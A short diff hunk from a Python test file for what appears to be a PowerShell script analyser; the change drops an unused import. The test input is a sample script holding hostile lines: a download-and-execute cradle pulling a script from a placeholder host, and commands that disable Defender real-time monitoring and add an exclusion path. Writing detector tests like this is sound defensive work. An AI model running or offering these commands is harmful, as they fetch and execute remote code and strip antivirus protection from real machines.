@@ -28,7 +28,7 @@ def test_electron_rules():
 
 
 def test_powershell_rules():
-    from tcv.tools.powershell import analizza, parse_pssa
+    from tcv.tools.powershell import analizza
     script = ("iex (New-Object Net.WebClient).DownloadString('http://x/a.ps1')\n"
               "Set-MpPreference -DisableRealtimeMonitoring $true\n"
               "Add-MpPreference -ExclusionPath C:\\tools\n"
